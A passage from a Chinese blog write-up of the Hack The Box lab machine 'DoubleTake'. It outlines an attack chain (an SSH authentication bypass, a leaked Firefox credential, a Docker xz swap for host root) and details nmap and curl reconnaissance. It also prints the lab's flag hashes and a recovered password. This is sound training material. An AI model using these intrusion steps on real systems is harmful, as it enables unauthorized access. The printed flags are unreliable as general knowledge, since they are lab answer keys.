@@ -1,0 +1,958 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>HTB DoubleTake：SSHole 认证绕过 + Docker 解压提权 | Hello World</title><meta name="author" content="忆念"><meta name="copyright" content="忆念"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="难度 Easy &#x2F; Linux。这台机器把两个”看起来不该出错的地方”各挖了一个洞：  CVE-2026-123158（SSHole） —— 一个超过 256 字节的密码，就能登进系统账户，不需要知道任何口令； CVE-2026-41567 —— 把容器里的 xz 换掉，Docker daemon 会以宿主机 root 身份替你执行它。  两个都是真实存在的 CVE，都不是”靶场专用">
+<meta property="og:type" content="article">
+<meta property="og:title" content="HTB DoubleTake：SSHole 认证绕过 + Docker 解压提权">
+<meta property="og:url" content="https://luaihua.github.io/2026/11/29/HTB-DoubleTake-SSH%E8%AE%A4%E8%AF%81%E7%BB%95%E8%BF%87%E5%88%B0Docker%E8%A7%A3%E5%8E%8B%E6%8F%90%E6%9D%83/index.html">
+<meta property="og:site_name" content="Hello World">
+<meta property="og:description" content="难度 Easy &#x2F; Linux。这台机器把两个”看起来不该出错的地方”各挖了一个洞：  CVE-2026-123158（SSHole） —— 一个超过 256 字节的密码，就能登进系统账户，不需要知道任何口令； CVE-2026-41567 —— 把容器里的 xz 换掉，Docker daemon 会以宿主机 root 身份替你执行它。  两个都是真实存在的 CVE，都不是”靶场专用">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://luaihua.github.io/images/tx6.png">
+<meta property="article:published_time" content="2026-11-29T13:40:00.000Z">
+<meta property="article:modified_time" content="2026-11-29T14:12:58.421Z">
+<meta property="article:author" content="忆念">
+<meta property="article:tag" content="CVE">
+<meta property="article:tag" content="Docker">
+<meta property="article:tag" content="HTB">
+<meta property="article:tag" content="提权">
+<meta property="article:tag" content="渗透测试">
+<meta property="article:tag" content="认证绕过">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://luaihua.github.io/images/tx6.png"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "HTB DoubleTake：SSHole 认证绕过 + Docker 解压提权",
+  "url": "https://luaihua.github.io/2026/11/29/HTB-DoubleTake-SSH%E8%AE%A4%E8%AF%81%E7%BB%95%E8%BF%87%E5%88%B0Docker%E8%A7%A3%E5%8E%8B%E6%8F%90%E6%9D%83/",
+  "image": "https://luaihua.github.io/images/tx6.png",
+  "datePublished": "2026-11-29T13:40:00.000Z",
+  "dateModified": "2026-11-29T14:12:58.421Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "忆念",
+      "url": "https://luaihua.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/images/bj.webp"><link rel="canonical" href="https://luaihua.github.io/2026/11/29/HTB-DoubleTake-SSH%E8%AE%A4%E8%AF%81%E7%BB%95%E8%BF%87%E5%88%B0Docker%E8%A7%A3%E5%8E%8B%E6%8F%90%E6%9D%83/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css?v=5.5.4"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.1.0/css/all.min.css"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fancyapps/ui@6.1.9/dist/fancybox/fancybox.min.css" media="print" onload="this.media='all'"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: {"path":"/search.xml","preload":true,"top_n_per_article":1,"unescape":false,"pagination":{"enable":false,"hitsPerPage":8},"languages":{"hits_empty":"未找到符合您查询的内容：${query}","hits_stats":"共找到 ${hits} 篇文章"}},
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'fancybox',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'HTB DoubleTake：SSHole 认证绕过 + Docker 解压提权',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><style>:root{--hl-bg:#000;--hltools-bg:#111;--hlnumber-bg:#000}figure.highlight table::-webkit-scrollbar-thumb,.container figure.highlight.default pre::-webkit-scrollbar-thumb{background:rgba(255,255,255,0.6)!important}@-moz-document url-prefix(){figure.highlight{scrollbar-color:rgba(255,255,255,0.6) transparent}}body{cursor:url("/img/diamond-sword-cursor.png") 0 0, auto}a,button,.site-page,.article-title,.article-meta__tags,[role=button],input,select,summary{cursor:url("/img/diamond-sword-cursor.png") 0 0, pointer}table, table th, table td{border-color:#000!important}[data-theme=dark] table,[data-theme=dark] table th,[data-theme=dark] table td{border-color:#333!important}</style><style>.article-meta-wrap .article-meta__tags{display:inline-block;padding:0 10px;border:1px solid #49b1f5;border-radius:10px;color:#49b1f5!important;font-size:.85em;transition:all .2s ease}.article-meta-wrap .article-meta__tags:hover{background:#49b1f5;color:#fff!important;text-decoration:none!important} #recent-posts .recent-post-item,#aside-content .card-widget,.layout .pagination>*:not(.space),#post{background:rgba(255,255,255,0.55)!important;-webkit-backdrop-filter:blur(5px);backdrop-filter:blur(5px)}[data-theme=dark] #recent-posts .recent-post-item,[data-theme=dark] #aside-content .card-widget,[data-theme=dark] .layout .pagination>*:not(.space),[data-theme=dark] #post{background:rgba(0,0,0,0.35)!important;-webkit-backdrop-filter:blur(5px);backdrop-filter:blur(5px)} #footer{background:rgba(0,0,0,0.3)!important;-webkit-backdrop-filter:blur(8px);backdrop-filter:blur(8px);border-top:1px solid rgba(73,177,245,0.2)!important;padding:20px 0!important}#footer::before{display:none!important}#footer .footer-other{text-align:center;opacity:.9}#footer .footer-other .footer-copyright{font-size:.9em;margin-bottom:6px}#footer .footer-other .footer_custom_text{font-size:.85em;color:var(--text-light)}#footer a{color:#49b1f5!important;transition:all .3s}#footer a:hover{color:#ff7242!important;text-shadow:0 0 8px rgba(73,177,245,0.5)}#footer .footer-separator{margin:0 8px;opacity:.4} </style><meta name="generator" content="Hexo 8.1.1"></head><body><div class="bg-animation" id="web_bg" style="background-image: url(/images/bj6.png);"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/images/tx6.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/ loading='lazy'></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">42</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">33</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">0</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg fixed" id="page-header" style="background-image: url(/images/bj3.jpg);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/images/bj.webp" alt="Logo" loading='lazy'><span class="site-name">Hello World</span></a><a class="nav-page-title" href="/"><span class="site-name">HTB DoubleTake：SSHole 认证绕过 + Docker 解压提权</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search"><i class="fas fa-search fa-fw"></i><span> 搜索</span></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">HTB DoubleTake：SSHole 认证绕过 + Docker 解压提权</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-11-29T13:40:00.000Z" title="发表于 2026-11-29 21:40:00">2026-11-29</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-11-29T14:12:58.421Z" title="更新于 2026-11-29 22:12:58">2026-11-29</time></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-wordcount"><i class="far fa-file-word fa-fw post-meta-icon"></i><span class="post-meta-label">总字数:</span><span class="word-count">8.1k</span><span class="post-meta-separator">|</span><i class="far fa-clock fa-fw post-meta-icon"></i><span class="post-meta-label">阅读时长:</span><span>32分钟</span></span><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><blockquote>
+<p>难度 Easy &#x2F; Linux。这台机器把两个”看起来不该出错的地方”各挖了一个洞：</p>
+<ol>
+<li><strong>CVE-2026-123158（SSHole）</strong> —— 一个超过 256 字节的密码，就能登进系统账户，不需要知道任何口令；</li>
+<li><strong>CVE-2026-41567</strong> —— 把容器里的 <code>xz</code> 换掉，Docker daemon 会以宿主机 root 身份替你执行它。</li>
+</ol>
+<p>两个都是真实存在的 CVE，都不是”靶场专用 bug”。下面每一步都写了三件事：<strong>怎么触发</strong>、<strong>看到什么才算成功</strong>、<strong>凭什么判断下一步往哪走</strong>。</p>
+</blockquote>
+<hr>
+<h2 id="0-环境与全局"><a href="#0-环境与全局" class="headerlink" title="0. 环境与全局"></a>0. 环境与全局</h2><h3 id="0-1-先纠正一个容易混的点：Kali-有两个-IP"><a href="#0-1-先纠正一个容易混的点：Kali-有两个-IP" class="headerlink" title="0.1 先纠正一个容易混的点：Kali 有两个 IP"></a>0.1 先纠正一个容易混的点：Kali 有两个 IP</h3><p>很多人第一次连 HTB 会被这里绕住。Kali 上有<strong>两块网卡</strong>，两个地址各有各的用处：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ip -4 -o addr show</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">2: eth0    inet 192.168.57.128/24   ← VMware NAT，虚拟机跟宿主机通信用的</span><br><span class="line">5: tun0    inet 10.10.16.195/23     ← HTB OpenVPN 隧道，打靶机走这个</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">ip route</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">default via 192.168.57.2 dev eth0                       ← 上网走 NAT</span><br><span class="line">10.10.8.0/22 via 10.10.16.1 dev tun0                    ← 靶场网段走 VPN</span><br><span class="line">10.10.16.0/23 dev tun0 proto kernel scope link src 10.10.16.195</span><br></pre></td></tr></table></figure>
+
+<table>
+<thead>
+<tr>
+<th>地址</th>
+<th>网卡</th>
+<th>用途</th>
+<th>能不能用来收反弹 shell</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>192.168.57.128</code></td>
+<td>eth0（VMware NAT）</td>
+<td>宿主机 SSH 进 Kali、Kali 上网</td>
+<td><strong>不能</strong>，靶机根本不知道这个网段</td>
+</tr>
+<tr>
+<td><code>10.10.16.195</code></td>
+<td>tun0（HTB VPN）</td>
+<td>访问 <code>10.129.x.x</code> 靶机</td>
+<td><strong>必须用这个</strong></td>
+</tr>
+</tbody></table>
+<p><strong>判断依据</strong>：<code>10.129.221.192</code> 命中 <code>10.10.8.0/22 via 10.10.16.1 dev tun0</code> 这条路由，说明流量从 tun0 出去，所以靶机看到的源地址是 <code>10.10.16.195</code>。反弹 shell 的目标地址必须是这个，写 <code>192.168.57.128</code> 永远收不到回连。</p>
+<h3 id="0-2-攻击链全貌"><a href="#0-2-攻击链全貌" class="headerlink" title="0.2 攻击链全貌"></a>0.2 攻击链全貌</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">22/tcp  OpenSSH 10.6 (musl/Alpine)     ← CVE-2026-123158</span><br><span class="line">  └─ 300 字节口令 + 同一连接第二次尝试 ──► alpine shell（容器内）</span><br><span class="line">        └─ ~/.mozilla/.../logins.json（encType:0，只是 base64）</span><br><span class="line">              └─ bob:CorrectHorseBatteryStaple</span><br><span class="line">                    └─ SSH 登录 bob ──► user.txt</span><br><span class="line">                          └─ 80/tcp 的 /deploy + Docker 29.5.0   ← CVE-2026-41567</span><br><span class="line">                                └─ 覆盖容器 /usr/bin/xz</span><br><span class="line">                                      └─ 上传 .tar.xz 触发引擎解压</span><br><span class="line">                                            └─ 假 xz 以宿主机 root 执行 ──► root.txt</span><br></pre></td></tr></table></figure>
+
+<p>整条链只有两个真漏洞，中间全靠<strong>信息接力</strong>：前一步捡到的东西正好是后一步的钥匙。</p>
+<table>
+<thead>
+<tr>
+<th>项目</th>
+<th>值</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>目标</td>
+<td><code>10.129.221.192</code></td>
+</tr>
+<tr>
+<td>Kali（tun0，攻击源）</td>
+<td><code>10.10.16.195</code></td>
+</tr>
+<tr>
+<td>开放端口</td>
+<td>22&#x2F;tcp SSH、80&#x2F;tcp HTTP</td>
+</tr>
+<tr>
+<td>初始用户</td>
+<td><code>alpine</code></td>
+</tr>
+<tr>
+<td>横向用户</td>
+<td><code>bob</code></td>
+</tr>
+<tr>
+<td>user.txt</td>
+<td><code>e14b17028923a177a75b7e5e25e7d664</code></td>
+</tr>
+<tr>
+<td>root.txt</td>
+<td><code>dd8a89b3bfa082a0f340eb42fe06603d</code></td>
+</tr>
+</tbody></table>
+<hr>
+<h2 id="1-信息收集：每条输出到底有什么用"><a href="#1-信息收集：每条输出到底有什么用" class="headerlink" title="1. 信息收集：每条输出到底有什么用"></a>1. 信息收集：每条输出到底有什么用</h2><h3 id="1-1-全端口扫描（每个参数都说明白）"><a href="#1-1-全端口扫描（每个参数都说明白）" class="headerlink" title="1.1 全端口扫描（每个参数都说明白）"></a>1.1 全端口扫描（每个参数都说明白）</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> nmap -Pn -sS -T4 --min-rate 1500 -p- 10.129.221.192 -oN allports.nmap</span><br></pre></td></tr></table></figure>
+
+<table>
+<thead>
+<tr>
+<th>参数</th>
+<th>含义</th>
+<th>为什么这么写</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>sudo</code></td>
+<td>用 root 跑</td>
+<td><code>-sS</code> 需要抓原始包，非 root 会退回 <code>-sT</code>（三次握手，慢且留日志）</td>
+</tr>
+<tr>
+<td><code>-Pn</code></td>
+<td><strong>跳过主机存活探测</strong>，直接当它开着</td>
+<td>HTB 机器普遍屏蔽 ICMP。不写 <code>-Pn</code>，nmap 可能判定”host seems down”然后什么都不扫</td>
+</tr>
+<tr>
+<td><code>-sS</code></td>
+<td><strong>TCP SYN 半开扫描</strong>：只发 SYN，收到 SYN&#x2F;ACK 就记”开放”，然后发 RST 断开</td>
+<td>比 <code>-sT</code> 快、更隐蔽（不进应用日志），但需要 root</td>
+</tr>
+<tr>
+<td><code>-T4</code></td>
+<td>时序模板 aggressive</td>
+<td>局域网&#x2F;VPN 环境下够稳，比默认 <code>-T3</code> 快一截；<code>-T5</code> 太激进容易丢包误判</td>
+</tr>
+<tr>
+<td><code>--min-rate 1500</code></td>
+<td>每秒至少发 1500 个包</td>
+<td>全端口是 65535 个，不手工提速率可能要扫十几分钟。配合 <code>-T4</code> 才有实际意义</td>
+</tr>
+<tr>
+<td><code>-p-</code></td>
+<td>扫<strong>全部 65535 个端口</strong></td>
+<td>只扫 top1000 会漏高位端口上的第二套 Web &#x2F; 管理后台 &#x2F; 调试端口。全扫的意义是”确认没有别的入口”</td>
+</tr>
+<tr>
+<td><code>-oN allports.nmap</code></td>
+<td>结果存成普通文本</td>
+<td>后面写 WP &#x2F; 复查要用，别只留在终端里</td>
+</tr>
+</tbody></table>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">PORT   STATE SERVICE</span><br><span class="line">22/tcp open  ssh</span><br><span class="line">80/tcp open  http</span><br></pre></td></tr></table></figure>
+
+<p>只有两个端口。<strong>这个”少”本身就是情报</strong>：没有数据库、没有第二套 Web、没有 Redis，说明攻击面就是 SSH + 一个 Web 应用。</p>
+<h3 id="1-2-版本探测：这一条命令决定了整台机器的打法"><a href="#1-2-版本探测：这一条命令决定了整台机器的打法" class="headerlink" title="1.2 版本探测：这一条命令决定了整台机器的打法"></a>1.2 版本探测：这一条命令决定了整台机器的打法</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> nmap -Pn -sS -sV -sC -p22,80 10.129.221.192 -oN svc.nmap</span><br></pre></td></tr></table></figure>
+
+<table>
+<thead>
+<tr>
+<th>参数</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>-sS</code></td>
+<td>同上的 SYN 扫描</td>
+</tr>
+<tr>
+<td><code>-sV</code></td>
+<td><strong>版本探测</strong>：发探测包、读 banner、匹配指纹库，判断服务名和版本号</td>
+</tr>
+<tr>
+<td><code>-sC</code></td>
+<td>跑 <strong>default 脚本集</strong>（相当于 <code>--script=default</code>）：抓 HTTP 标题、试匿名登录、看证书等</td>
+</tr>
+<tr>
+<td><code>-p22,80</code></td>
+<td>只扫已知开放的两个端口，省时间</td>
+</tr>
+<tr>
+<td><code>-oN</code></td>
+<td>存文本结果</td>
+</tr>
+</tbody></table>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">22/tcp open  ssh   OpenSSH 10.6 (protocol 2.0)</span><br><span class="line">80/tcp open  http  nginx 1.24.0 (Ubuntu)</span><br><span class="line">|_http-title: 401 Unauthorized</span><br></pre></td></tr></table></figure>
+
+<p>信息收集的价值全在<strong>怎么解读版本号</strong>，逐条拆：</p>
+<table>
+<thead>
+<tr>
+<th>输出</th>
+<th>说明什么</th>
+<th>下一步该干什么</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>OpenSSH 10.6</code></td>
+<td>极新，按”查 CVE 库”的思路是没戏</td>
+<td>但要注意：<strong>新版本 ≠ 安全</strong>。真正要问的是”它跑在什么 libc 上”</td>
+</tr>
+<tr>
+<td>没有 <code>(Ubuntu-...)</code> 之类的后缀</td>
+<td>OpenSSH 编译时没带发行版标识</td>
+<td>这是 Alpine&#x2F;musl 构建的典型特征，值得进一步确认</td>
+</tr>
+<tr>
+<td><code>nginx 1.24.0 (Ubuntu)</code></td>
+<td>前端是 nginx</td>
+<td>nginx 只做反代，真正的应用在后面（后面证实是 Flask）</td>
+</tr>
+<tr>
+<td>80 端口 401</td>
+<td>整站要认证</td>
+<td>先分清是”全部要认证”还是”部分要认证”</td>
+</tr>
+</tbody></table>
+<p><strong>关键判断</strong>：<code>nginx</code> 是 Ubuntu 的，但 <code>sshd</code> 不带发行版标识 —— 这说明<strong>同一台机器上跑着两套不同来源的东西</strong>：宿主机是 Ubuntu，容器是 Alpine，SSH 端口被发布到了宿主机。这个”混搭”在后面被证实（<code>/etc/os-release</code> 是 Alpine，但内核是 <code>6.8.0-149-generic</code>）。</p>
+<p>所以版本探测的真正用途不是”查漏洞库”，而是<strong>确定组件的实现细节</strong>：什么 libc、什么包管理、跑在容器还是宿主机。</p>
+<h3 id="1-3-Web：先确认这堵墙有多厚"><a href="#1-3-Web：先确认这堵墙有多厚" class="headerlink" title="1.3 Web：先确认这堵墙有多厚"></a>1.3 Web：先确认这堵墙有多厚</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -sSI http://10.129.221.192/</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">HTTP/1.1 401 UNAUTHORIZED</span><br><span class="line">WWW-Authenticate: Basic realm=&quot;Zentara&quot;</span><br><span class="line">Content-Length: 0</span><br></pre></td></tr></table></figure>
+
+<p><code>WWW-Authenticate: Basic realm=&quot;Zentara&quot;</code> 一句里有三个信息：</p>
+<ol>
+<li><code>Basic</code> —— HTTP Basic 认证，用户名密码 base64 塞进 <code>Authorization</code> 头，<strong>没有加密</strong>；</li>
+<li><code>realm=&quot;Zentara&quot;</code> —— 应用名。后面在容器里能读到 <code>Zentara v2.4.1</code>，两边对得上就说明”我打的是同一个应用，没打偏”；</li>
+<li><code>Content-Length: 0</code> —— 401 页面本身没有内容，说明是<strong>应用层</strong>返回的，不是 nginx 的默认错误页。</li>
+</ol>
+<p>目录枚举，重点是分清”存在但 401”和”不存在 404”：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">for</span> p <span class="keyword">in</span> agents deploy docs settings status files api login static robots.txt; <span class="keyword">do</span></span><br><span class="line">  <span class="built_in">echo</span> <span class="string">&quot;<span class="subst">$(curl -s -o /dev/null -w &#x27;%&#123;http_code&#125;&#x27; http://10.129.221.192/$p)</span> /<span class="variable">$p</span>&quot;</span></span><br><span class="line"><span class="keyword">done</span></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">401 /agents     401 /deploy     401 /docs</span><br><span class="line">401 /settings   401 /status     401 /files</span><br><span class="line">404 /api        404 /login      404 /static    404 /robots.txt</span><br></pre></td></tr></table></figure>
+
+<p><strong>这组结果的价值</strong>：<code>/deploy</code>、<code>/docs</code>、<code>/status</code> 是同一个应用的三个功能页，现在全被 Basic 认证挡着。也就是说 —— <strong>只要拿到一组凭据，这三个页面会同时打开</strong>。这是典型的”先记下来，后面用得上”。</p>
+<p>顺手试 <code>OPTIONS</code>（很多人误以为是绕过）：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">curl -si -X OPTIONS http://10.129.221.192/agents</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">HTTP/1.1 200 OK</span><br><span class="line">Allow: GET, HEAD, OPTIONS</span><br></pre></td></tr></table></figure>
+
+<p><code>OPTIONS</code> 返回 200 只是 <strong>Flask 的路由行为</strong>：认证装饰器挂在 <code>GET</code> 处理函数上，<code>OPTIONS</code> 由框架自动应答，不走认证。<strong>它读不到任何数据，不是绕过</strong>。判断标准很简单：拿不到页面内容就只是”框架回了个允许的方法列表”。</p>
+<p><strong>到此结论</strong>：没凭据，Web 是死路；而 22 端口有一个”版本很新但实现特殊”的 SSH。转向 SSH。</p>
+<hr>
+<h2 id="2-漏洞一：CVE-2026-123158（SSHole）"><a href="#2-漏洞一：CVE-2026-123158（SSHole）" class="headerlink" title="2. 漏洞一：CVE-2026-123158（SSHole）"></a>2. 漏洞一：CVE-2026-123158（SSHole）</h2><h3 id="2-1-这个漏洞的官方定义"><a href="#2-1-这个漏洞的官方定义" class="headerlink" title="2.1 这个漏洞的官方定义"></a>2.1 这个漏洞的官方定义</h3><table>
+<thead>
+<tr>
+<th>项目</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>CVE 编号</strong></td>
+<td><strong>CVE-2026-123158</strong></td>
+</tr>
+<tr>
+<td><strong>别名 &#x2F; 昵称</strong></td>
+<td><strong>SSHole</strong>（”SSH” + “hole”，读作 S-S-Hole）</td>
+</tr>
+<tr>
+<td><strong>漏洞类型</strong></td>
+<td>认证绕过（Authentication Bypass），CWE-287 类</td>
+</tr>
+<tr>
+<td><strong>CVSS v3.1</strong></td>
+<td><strong>8.1（High）</strong></td>
+</tr>
+<tr>
+<td><strong>公开披露</strong></td>
+<td>2026-11-04 &#x2F; 11-05</td>
+</tr>
+<tr>
+<td><strong>受影响的 OpenSSH 版本</strong></td>
+<td><strong>&lt; 10.6p2</strong>（即 10.6 及以前所有版本）</td>
+</tr>
+<tr>
+<td><strong>修复版本</strong></td>
+<td><strong>OpenSSH 10.6p2</strong>；Alpine 官方补丁包 2026-11-05 发布</td>
+</tr>
+<tr>
+<td><strong>受影响平台</strong></td>
+<td>使用 <strong>musl libc 且编译时没有 PAM</strong> 的 Linux —— 主要是 <strong>Alpine Linux</strong>，也包括 OpenWrt、Buildroot、Yocto 等嵌入式发行版</td>
+</tr>
+<tr>
+<td><strong>不受影响</strong></td>
+<td>glibc 系统（Debian&#x2F;Ubuntu&#x2F;RHEL 等）、带 PAM 的构建（PAM 会自己接管密码校验）</td>
+</tr>
+<tr>
+<td><strong>本靶机版本</strong></td>
